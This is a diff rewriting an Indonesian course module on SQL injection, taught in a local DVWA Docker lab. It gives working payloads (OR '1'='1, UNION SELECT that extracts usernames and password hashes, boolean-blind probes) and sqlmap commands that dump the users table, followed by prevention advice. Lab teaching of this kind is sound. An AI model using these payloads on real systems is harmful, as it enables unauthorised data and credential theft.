@@ -1,320 +1,332 @@
-# 💉 Pertemuan 9: Web Application Security - SQL Injection
+# 💉 Pertemuan 9: Web Application Security — SQL Injection
 
 ## Daftar Isi
-0. [Setup Lab (Wajib Dibaca Dulu)](#0-setup-lab-wajib-dibaca-dulu)
-1. [Pengantar SQL Injection](#1-pengantar-sql-injection)
-2. [Cara Kerja SQL Injection](#2-cara-kerja-sql-injection)
-3. [Jenis-Jenis SQL Injection](#3-jenis-jenis-sql-injection)
-4. [Hands-On: Setup Lab DVWA (Damn Vulnerable Web App)](#4-hands-on-setup-lab-dvwa-damn-vulnerable-web-app)
-5. [Hands-On: Manual Union-Based SQL Injection](#5-hands-on-manual-union-based-sql-injection)
-6. [Hands-On: Automated SQL Injection dengan sqlmap](#6-hands-on-automated-sql-injection-dengan-sqlmap)
-7. [Deteksi dan Pencegahan](#7-deteksi-dan-pencegahan)
+1. [Konsep SQL Injection](#1-konsep-sql-injection)
+2. [Jenis-Jenis SQL Injection](#2-jenis-jenis-sql-injection)
+3. [Setup Lab](#3-setup-lab)
+4. [Lab A: Union-Based SQL Injection (Manual)](#4-lab-a-union-based-sql-injection-manual)
+5. [Lab B: Otomatisasi dengan sqlmap](#5-lab-b-otomatisasi-dengan-sqlmap)
+6. [Lab C: Blind SQL Injection](#6-lab-c-blind-sql-injection)
+7. [Pencegahan](#7-pencegahan)
 8. [Latihan Mandiri](#8-latihan-mandiri)
+9. [Cleanup](#9-cleanup)
 
 ---
 
-## 0. Setup Lab (Wajib Dibaca Dulu)
+## 1. Konsep SQL Injection
 
-Lab Pertemuan 9, 10, dan 11 memakai **satu compose file yang sama**: `Labs/docker-compose-p9.yml` (2 container: `attacker-web` dan `dvwa-target`). Clone dulu repository-nya kalau belum:
+**SQL Injection (SQLi)** terjadi ketika aplikasi memasukkan input pengguna langsung ke dalam query SQL tanpa pemisahan yang aman. Akibatnya, penyerang bisa mengubah arti query tersebut.
+
+```sql
+-- Query yang dibuat aplikasi:
+SELECT first_name, last_name FROM users WHERE user_id = '<input>';
+
+-- Input normal (1):
+SELECT first_name, last_name FROM users WHERE user_id = '1';
+
+-- Input penyerang (1' OR '1'='1):
+SELECT first_name, last_name FROM users WHERE user_id = '1' OR '1'='1';
+-- Kondisi OR '1'='1' selalu benar, sehingga SEMUA baris dikembalikan.
+```
+
+Dampaknya: penyerang bisa membaca data yang tidak seharusnya ia lihat, bahkan mengubah atau menghapus data.
+
+---
+
+## 2. Jenis-Jenis SQL Injection
+
+| Jenis | Cara penyerang mendapat data | Contoh di lab ini |
+| :---- | :--------------------------- | :---------------- |
+| **In-band (Union-based)** | Hasil query ditampilkan langsung di halaman | Lab A |
+| **Blind (Boolean-based)** | Tidak ada data di halaman; penyerang menebak lewat perbedaan respon "benar/salah" | Lab C |
+| **Out-of-band** | Data dikirim lewat jalur lain (DNS/HTTP dari database) | Konsep saja |
+
+---
+
+## 3. Setup Lab
+
+Lab ini memakai dua container dari `Labs/docker-compose-p9.yml`. Lab yang sama dipakai juga di Pertemuan 10 dan 11.
+
+| Container | Peran | Alamat dari dalam network Docker |
+| :-------- | :---- | :------------------------------- |
+| `attacker-web` | Kali Linux, tempat kita menjalankan sqlmap | — |
+| `dvwa-target` | DVWA (aplikasi web yang sengaja rentan) | `dvwa-target` |
+
+Dari browser host, DVWA diakses di `http://localhost:8080`.
+
+### Langkah 3.1 — Jalankan container
 
 ```bash
 git clone https://github.com/Muhammad-Ikhwan-Fathulloh/Network-Security-Course-Bank.git
 cd Network-Security-Course-Bank/Labs
-
 docker compose -f docker-compose-p9.yml up -d
 docker compose -f docker-compose-p9.yml ps
 ```
 
-Output `ps` harus menunjukkan 2 container `Up`: `attacker-web` dan `dvwa-target`.
+Output `ps` harus menampilkan `attacker-web` dan `dvwa-target` dengan status `Up`.
 
-### ⚠️ Langkah WAJIB sebelum login DVWA
+### Langkah 3.2 — Buat database DVWA (sekali saja)
 
-Database DVWA masih kosong saat container baru dibuat. Kalau langkah ini dilewati, login akan selalu gagal:
+DVWA baru bisa dipakai setelah databasenya dibuat.
 
-1. Buka browser → `http://localhost:8080/setup.php`
-2. Scroll ke bawah, klik tombol **Create / Reset Database**
-3. Tunggu sampai muncul pesan sukses (tabel-tabel dibuat)
-4. Buka `http://localhost:8080/login.php` → login dengan `admin` / `password`
-5. Klik menu **DVWA Security** (sidebar kiri) → set level ke **Low** → klik **Submit**
+1. Buka `http://localhost:8080/setup.php`
+2. Klik **Create / Reset Database**
+3. Tunggu sampai muncul pesan bahwa database berhasil dibuat
 
-### Install tools di attacker-web (sekali saja)
+### Langkah 3.3 — Login dan atur security level
+
+1. Buka `http://localhost:8080/login.php`
+2. Isi Username `admin` dan Password `password`, lalu klik **Login**
+3. Klik **DVWA Security** di sidebar kiri
+4. Pilih **Low** di dropdown, lalu klik **Submit**
+5. Pastikan pojok kanan atas bertuliskan `Security Level: low`
+
+Level **Low** dipakai di semua lab pertemuan ini. Level Medium dan High sengaja dibuat lebih sulit.
+
+### Langkah 3.4 — Pasang tools di attacker-web (sekali saja)
 
 ```bash
 docker compose -f docker-compose-p9.yml exec attacker-web bash
-apt-get update && apt-get install -y sqlmap curl nmap nikto python3 python3-pip
+apt-get update && apt-get install -y sqlmap curl nmap nikto python3
+exit
 ```
 
-> Image Kali diunduh langsung dari internet saat `apt-get`, jadi proses ini butuh koneksi internet dan memakan waktu ±2-3 menit sekali di awal. Setelah itu tools tetap ada selama container belum dihapus (`down -v`).
+Instalasi memakan waktu sekitar 2–3 menit dan membutuhkan internet. Tools tetap ada selama container belum dihapus.
 
-### Cleanup setelah selesai praktik
-
-```bash
-cd Labs
-docker compose -f docker-compose-p9.yml down -v
-```
+> **Troubleshooting setup**
+> - **Login gagal terus** → ulangi Langkah 3.2. Database belum dibuat atau sudah ter-reset.
+> - **`localhost:8080` tidak terbuka** → cek `docker compose -f docker-compose-p9.yml logs dvwa-target`. Tunggu sampai muncul baris Apache berjalan.
+> - **Port 8080 sudah dipakai** → matikan lab lain dulu dengan `docker compose down` di folder lab tersebut.
 
 ---
 
-## 1. Pengantar SQL Injection
+## 4. Lab A: Union-Based SQL Injection (Manual)
 
-**SQL Injection (SQLi)** adalah kerentanan keamanan web yang memungkinkan penyerang untuk mengganggu query yang dibuat oleh aplikasi ke database. Penyerang biasanya dapat melihat data yang tidak seharusnya mereka akses, atau bahkan mengubah/menghapus data tersebut.
+Tujuan: memahami bagaimana query asli bisa diubah, langkah demi langkah, tanpa tool otomatis.
 
----
+Buka menu **SQL Injection** di DVWA. Semua payload di bawah diketik di kolom **User ID**, lalu klik **Submit**.
 
-## 2. Cara Kerja SQL Injection
+> **Catatan:** `#` adalah tanda komentar SQL. Ia membuang sisa query asli. Di form, ketik apa adanya. Kalau ditaruh langsung di URL, tulis `%23`.
 
-SQLi terjadi ketika aplikasi mengambil input pengguna dan menggabungkannya langsung ke dalam query SQL tanpa sanitasi yang benar.
+### Langkah 4.1 — Cek apakah input masuk ke query
 
-```sql
--- Query Normal di Server
-"SELECT * FROM users WHERE id = " + userInput;
+| Input | Hasil yang diharapkan |
+| :---- | :-------------------- |
+| `1` | Muncul satu user (First name dan Surname) |
+| `1'` | Muncul error SQL, misalnya `You have an error in your SQL syntax` |
 
--- Jika userInput = 1
-SELECT * FROM users WHERE id = 1;
+Error pada `1'` membuktikan input Anda masuk langsung ke query tanpa dibersihkan.
 
--- Jika userInput = 1 OR 1=1
-SELECT * FROM users WHERE id = 1 OR 1=1; -- Menampilkan SEMUA user!
-```
+### Langkah 4.2 — Hitung jumlah kolom dengan ORDER BY
 
----
+Coba satu per satu:
 
-## 3. Jenis-Jenis SQL Injection
-
-1. **In-band SQLi (Classic)**: Penyerang menggunakan saluran komunikasi yang sama untuk melancarkan serangan dan mengambil hasil (misal: Union-based atau Error-based).
-2. **Inferential SQLi (Blind)**: Penyerang tidak bisa melihat data langsung, tapi bisa menyimpulkan data berdasarkan respon server (misal: Boolean-based atau Time-based).
-3. **Out-of-band SQLi**: Penyerang menggunakan saluran komunikasi berbeda (misal: DNS atau HTTP request dari database).
-
----
-
-## 4. Hands-On: Setup Lab DVWA (Damn Vulnerable Web App)
-
-Tujuan: memastikan DVWA siap dipakai sebelum mulai serangan.
-
-**Langkah 4.1 — Pastikan container berjalan**
-
-Dari terminal host, di folder `Labs`:
-```bash
-docker compose -f docker-compose-p9.yml ps
-```
-Yang harus terlihat: `attacker-web` dan `dvwa-target` dengan status `Up`.
-
-**Langkah 4.2 — Buat database DVWA (sekali saja)**
-
-1. Buka browser → `http://localhost:8080/setup.php`
-2. Scroll ke bawah, klik **Create / Reset Database**
-3. Tunggu sampai halaman menampilkan pesan database berhasil dibuat
-
-**Langkah 4.3 — Login**
-
-1. Buka `http://localhost:8080/login.php`
-2. Username: `admin` — Password: `password` — klik **Login**
-3. Setelah masuk, Anda berada di halaman **Welcome**
-
-**Langkah 4.4 — Set security level ke Low**
-
-1. Klik menu **DVWA Security** di sidebar kiri
-2. Pada dropdown **Security Level**, pilih **Low**
-3. Klik **Submit**
-4. Pastikan teks di pojok kanan atas tertulis `Security Level: low`
-
-**Langkah 4.5 — Buka halaman SQL Injection**
-
-Klik menu **SQL Injection** di sidebar. Akan muncul form dengan kolom **User ID** dan tombol **Submit**.
-
-> **Troubleshooting:**
-> - Login gagal terus → ulangi langkah 4.2 (database belum dibuat / sudah ter-reset).
-> - Halaman `localhost:8080` tidak terbuka → cek `docker compose -f docker-compose-p9.yml logs dvwa-target`, tunggu beberapa detik sampai muncul "apache2 ... started".
-> - Port 8080 sudah dipakai lab lain → matikan lab itu dulu (`docker compose down`) lalu ulangi `up -d`.
-
----
-
-## 5. Hands-On: Manual Union-Based SQL Injection
-
-Semua payload di bagian ini diketik di kolom **User ID** pada halaman SQL Injection (security Low), lalu klik **Submit**.
-
-> **Catatan:** Karakter `#` dipakai sebagai komentar SQL untuk membuang sisa query asli. Saat mengetik di form, cukup tulis apa adanya. Kalau Anda menaruh payload langsung di URL bar, ganti `#` menjadi `%23`.
-
-**Langkah 5.1 — Mencari titik kerentanan**
-
-1. Ketik `1` lalu Submit → muncul data user dengan First name dan Surname.
-2. Ketik `1'` (dengan tanda petik) lalu Submit → muncul error SQL seperti `You have an error in your SQL syntax`.
-3. Error itu membuktikan input Anda masuk langsung ke query SQL. Aplikasi rentan.
-
-**Langkah 5.2 — Menentukan jumlah kolom dengan ORDER BY**
-
-Ketik satu per satu lalu Submit:
-```sql
-1' ORDER BY 1#
-1' ORDER BY 2#
-1' ORDER BY 3#
-```
-- `ORDER BY 1` dan `ORDER BY 2` → data tetap muncul normal.
-- `ORDER BY 3` → muncul error `Unknown column '3' in 'order clause'`.
+| Input | Hasil yang diharapkan |
+| :---- | :-------------------- |
+| `1' ORDER BY 1#` | Data tampil normal |
+| `1' ORDER BY 2#` | Data tampil normal |
+| `1' ORDER BY 3#` | Error `Unknown column '3' in 'order clause'` |
 
 Kesimpulan: query asli memiliki **2 kolom**.
 
-**Langkah 5.3 — Mencari kolom yang ditampilkan di layar**
+### Langkah 4.3 — Cari kolom yang tampil di layar
 
-Ketik:
 ```sql
 1' UNION SELECT 1,2#
 ```
-Di layar akan muncul hasil dengan angka `1` dan `2` pada kolom First name dan Surname. Kolom inilah yang bisa kita isi dengan data pilihan kita.
 
-> Kalau yang muncul hanya data user biasa tanpa `1` dan `2`, berarti query UNION Anda tidak dijalankan — cek apakah ada spasi yang hilang dan security level sudah `low`.
+Angka `1` dan `2` akan muncul di First name dan Surname. Kolom inilah yang bisa kita isi dengan data pilihan kita.
 
-**Langkah 5.4 — Mengambil informasi database**
+> Jika hanya data user biasa yang muncul, pastikan security level sudah `low` dan tidak ada spasi yang hilang.
 
-Ketik:
+### Langkah 4.4 — Ambil nama database dan user
+
 ```sql
 1' UNION SELECT database(), user()#
 ```
-Yang muncul di layar:
-- First name: nama database (`dvwa`)
-- Surname: user database yang dipakai aplikasi (contoh: `dvwa@...`)
 
-**Langkah 5.5 — Mengambil daftar tabel**
+- First name → nama database (`dvwa`)
+- Surname → user database yang dipakai aplikasi
 
-Ketik:
+### Langkah 4.5 — Ambil daftar tabel
+
 ```sql
 1' UNION SELECT table_name, NULL FROM information_schema.tables WHERE table_schema='dvwa'#
 ```
-Akan muncul daftar tabel di database `dvwa`, termasuk `users`.
 
-**Langkah 5.6 — Mengambil kolom tabel users**
+Di antara hasilnya akan terlihat tabel `users`.
 
-Ketik:
+### Langkah 4.6 — Ambil nama kolom tabel users
+
 ```sql
 1' UNION SELECT column_name, NULL FROM information_schema.columns WHERE table_name='users'#
 ```
-Akan muncul nama kolom seperti `user`, `password`, dll.
 
-**Langkah 5.7 — Mengambil username dan password hash**
+Akan muncul kolom seperti `user` dan `password`.
 
-Ketik:
+### Langkah 4.7 — Ambil username dan hash password
+
 ```sql
 1' UNION SELECT user, password FROM users#
 ```
-Akan muncul daftar username dan hash password (format MD5, contoh `5f4dcc3b5aa765d61d8327deb882cf99` untuk `password`).
 
-> Catat satu hash untuk dibandingkan di Pertemuan 2 (MD5) — hash ini bisa dicocokkan dengan kamus untuk mendapatkan password asli.
+Akan muncul username beserta hash MD5-nya. Contoh: hash `5f4dcc3b5aa765d61d8327deb882cf99` adalah hash dari kata `password`. Catat satu hash untuk dibahas di Pertemuan 2 (fungsi hash dan MD5).
 
 ---
 
-## 6. Hands-On: Automated SQL Injection dengan sqlmap
+## 5. Lab B: Otomatisasi dengan sqlmap
 
-`sqlmap` adalah tool open-source yang mendeteksi dan mengeksploitasi celah SQLi secara otomatis.
+`sqlmap` mengerjakan ulang langkah-langkah Lab A secara otomatis. Karena halaman DVWA butuh sesi login, kita kirim cookie dari browser.
 
-`sqlmap` mengotomatiskan apa yang sudah Anda lakukan manual di section 5. Karena sqlmap perlu tahu sesi login Anda, kita kirim cookie dari browser.
+### Langkah 5.1 — Ambil cookie dari browser
 
-**Langkah 6.1 — Ambil cookie dari browser**
-
-1. Di browser (sudah login DVWA, security Low), tekan `F12`
+1. Di browser (sudah login, security Low), tekan `F12`
 2. Buka tab **Application** (Chrome/Edge) atau **Storage** (Firefox)
-3. Di panel kiri pilih **Cookies** → `http://localhost:8080`
+3. Pilih **Cookies** → `http://localhost:8080`
 4. Catat dua nilai:
-   - `PHPSESSID` → contoh `k3j4h5...` (acak, tiap login berbeda)
-   - `security` → harus `low`
+   - `PHPSESSID` — string acak, berbeda untuk tiap sesi login
+   - `security` — harus `low`
 
-**Langkah 6.2 — Masuk ke container attacker**
+Di bagian berikut, ganti `PHPSESSID_ANDA` dengan nilai dari langkah ini.
 
-Dari folder `Labs` di terminal host:
+### Langkah 5.2 — Masuk ke container attacker
+
 ```bash
 docker compose -f docker-compose-p9.yml exec attacker-web bash
 ```
-Prompt berubah menjadi `root@...`, artinya Anda sudah di dalam Kali. Semua perintah 6.3–6.6 dijalankan di sini.
 
-> Dari dalam container, DVWA dipanggil dengan nama service `dvwa-target` (bukan `localhost`), karena keduanya berada di network `web-lab` yang sama.
+Prompt berubah menjadi `root@...`. Semua perintah sqlmap di bawah dijalankan di dalam sini. Target ditulis sebagai `dvwa-target`, bukan `localhost`, karena attacker dan DVWA berada di network Docker yang sama.
 
-**Langkah 6.3 — Cek apakah parameter `id` rentan**
+### Langkah 5.3 — Cek apakah parameter `id` rentan
 
-Ganti `PHPSESSID_ANDA` dengan nilai dari langkah 6.1:
 ```bash
 sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
   --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch
 ```
-Yang harus terlihat di akhir output:
-```
-sqlmap identified the following injection point(s) with a total of ... HTTP(s) requests:
----
-Parameter: id (GET)
-    Type: boolean-based blind / error-based / UNION query / time-based blind
-```
-Artinya sqlmap menemukan parameter `id` rentan.
 
-**Langkah 6.4 — Cek versi database dan web server (banner)**
+Di akhir output harus terlihat:
+
+```
+Parameter: id (GET)
+    Type: boolean-based blind
+    Type: error-based
+    Type: UNION query
+    ...
+```
+
+Artinya sqlmap menemukan parameter `id` yang rentan.
+
+### Langkah 5.4 — Lihat versi database (banner)
 
 ```bash
 sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
   --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch --banner
 ```
-Akan muncul baris seperti `back-end DBMS: MySQL ...` dan `banner: '...'`.
 
-**Langkah 6.5 — Lihat daftar database**
+Baris `back-end DBMS: ...` menunjukkan jenis database (MySQL/MariaDB).
+
+### Langkah 5.5 — Lihat daftar database
 
 ```bash
 sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
   --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch --dbs
 ```
-Akan muncul `available databases [n]:` dengan salah satunya `dvwa`.
 
-**Langkah 6.6 — Dump tabel users**
+Output `available databases` akan memuat `dvwa`.
+
+### Langkah 5.6 — Dump tabel users
 
 ```bash
 sqlmap -u "http://dvwa-target/vulnerabilities/sqli/?id=1&Submit=Submit" \
   --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch -D dvwa -T users --dump
 ```
-Hasil lengkap tersimpan di folder `/root/.local/share/sqlmap/output/dvwa-target/dump/dvwa/users.csv` di dalam container. Tampilkan dengan:
+
+Hasil juga disimpan sebagai CSV di dalam container:
+
 ```bash
 cat /root/.local/share/sqlmap/output/dvwa-target/dump/dvwa/users.csv
 ```
 
-> **Troubleshooting:**
-> - `target URL content is stable` atau parameter tidak ditemukan → pastikan `security=low` ada di cookie. Level Medium/High sengaja menyulitkan sqlmap.
-> - `all tested parameters do not appear to be injectable` → cookie `PHPSESSID` sudah kadaluarsa (biasanya setelah logout). Ambil ulang di langkah 6.1.
-> - sqlmap meminta konfirmasi → tambahkan `--batch` agar memakai jawaban default.
+> **Troubleshooting sqlmap**
+> - **`target URL content is stable` / parameter tidak rentan** → pastikan `security=low` ada di cookie.
+> - **`all tested parameters do not appear to be injectable`** → cookie sudah kedaluwarsa (misalnya setelah logout). Ulangi Langkah 5.1.
+> - **sqlmap meminta konfirmasi** → tambahkan `--batch` agar memakai jawaban default.
 
 ---
 
-## 7. Deteksi dan Pencegahan
+## 6. Lab C: Blind SQL Injection
 
-### 7.1 Prepared Statements (Parameterized Queries)
-Ini adalah cara paling efektif. Data pengguna tidak lagi dianggap sebagai bagian dari perintah SQL.
+Pada halaman ini, aplikasi tidak menampilkan data hasil query. Yang ditampilkan hanya apakah User ID ada atau tidak.
 
-```php
-// Contoh PHP PDO - AMAN
-$stmt = $pdo->prepare('SELECT * FROM users WHERE email = :email');
-$stmt->execute(['email' => $email]);
+### Langkah 6.1 — Amati perbedaan respon
+
+Buka menu **SQL Injection (Blind)** di DVWA, lalu coba input berikut:
+
+| Input | Respon yang muncul | Arti |
+| :---- | :----------------- | :--- |
+| `1` | `User ID exists in the database.` | Data ada |
+| `1' AND 1=1#` | `User ID exists in the database.` | Kondisi **benar** |
+| `1' AND 1=2#` | `User ID is MISSING from the database.` | Kondisi **salah** |
+
+Penyerang tidak perlu melihat data. Ia cukup mengajukan pertanyaan benar/salah berulang kali. Teknik inilah yang disebut **Boolean-based blind**.
+
+### Langkah 6.2 — Biarkan sqlmap mengerjakannya
+
+Dari dalam container `attacker-web`:
+
+```bash
+sqlmap -u "http://dvwa-target/vulnerabilities/sqli_blind/?id=1&Submit=Submit" \
+  --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch --technique=B --dbs
 ```
 
-### 7.2 Input Validation & Sanitization
-Hanya terima input yang sesuai format (misal: ID harus angka).
+`--technique=B` memaksa sqlmap hanya memakai teknik Boolean-based. Meski halaman tidak menampilkan data, nama database tetap bisa diambil satu karakter per satu.
 
-### 7.3 Principle of Least Privilege
-Database user untuk aplikasi web sebaiknya tidak memiliki akses `root` atau `DROP TABLE`.
+---
+
+## 7. Pencegahan
+
+| Cara | Keterangan |
+| :--- | :--------- |
+| **Prepared statement** (paling efektif) | Query dan data dikirim terpisah, sehingga input tidak pernah dianggap sebagai perintah SQL |
+| **Validasi input** | Terima hanya format yang benar, misalnya ID harus angka |
+| **Least privilege** | Akun database aplikasi tidak boleh punya hak seperti `DROP TABLE` atau akses `root` |
+| **Pesan error generik** | Jangan tampilkan error SQL mentah ke pengguna |
+
+Contoh prepared statement (PHP PDO):
+
+```php
+$stmt = $pdo->prepare('SELECT * FROM users WHERE user_id = :id');
+$stmt->execute(['id' => $_GET['id']]);
+```
 
 ---
 
 ## 8. Latihan Mandiri
 
-### Latihan 1: Blind SQL Injection
+1. **Union-based tanpa panduan.** Ulangi Lab A dari awal tanpa melihat langkah. Tulis setiap payload dan hasilnya di laporan.
+2. **Bandingkan manual vs sqlmap.** Jelaskan perbedaan jumlah langkah dan waktu yang dibutuhkan antara Lab A dan Lab B.
+3. **Blind dengan sqlmap.** Jalankan Lab C sampai sqlmap menampilkan nama tabel di database `dvwa`. Jelaskan mengapa prosesnya lebih lama daripada Lab B.
+4. **Bypass login di aplikasi lain.** Cari aplikasi latihan lain (bukan DVWA) dan coba login dengan `' OR '1'='1`. Jelaskan mengapa payload itu bisa berhasil.
 
-1. Di browser, buka menu **SQL Injection (Blind)** di DVWA (security tetap Low).
-2. Masukkan `1` lalu Submit — halaman hanya menampilkan "User ID exists in the database." atau "User ID is MISSING from the database." tanpa data.
-3. Coba `1' AND 1=1#` (kondisi benar → "exists") lalu `1' AND 1=2#` (kondisi salah → "MISSING"). Perbedaan respon inilah yang dimanfaatkan Boolean-based blind.
-4. Dari container `attacker-web`, jalankan:
+> Latihan di atas hanya boleh dilakukan di lab lokal. Jangan menguji situs atau server milik orang lain.
+
+---
+
+## 9. Cleanup
+
+Setelah selesai praktik:
+
 ```bash
-sqlmap -u "http://dvwa-target/vulnerabilities/sqli_blind/?id=1&Submit=Submit" \
-  --cookie="PHPSESSID=PHPSESSID_ANDA; security=low" --batch --technique=B --dbs
+cd Network-Security-Course-Bank/Labs
+docker compose -f docker-compose-p9.yml down -v
 ```
-5. Jelaskan di laporan: mengapa sqlmap tetap bisa mengambil nama database padahal halaman tidak menampilkan data?
 
-### Latihan 2: Bypass Login
-Cari aplikasi web latihan lain dan coba bypass form login menggunakan `' OR '1'='1`.
+`-v` juga menghapus volume, sehingga database DVWA ikut dihapus. Jalankan Langkah 3.2 lagi saat memulai ulang.
 
 ---
 
 ## 📚 Repository
+
 GitHub: https://github.com/Muhammad-Ikhwan-Fathulloh/Network-Security-Course-Bank
 
 Lab compose: `Labs/docker-compose-p9.yml`
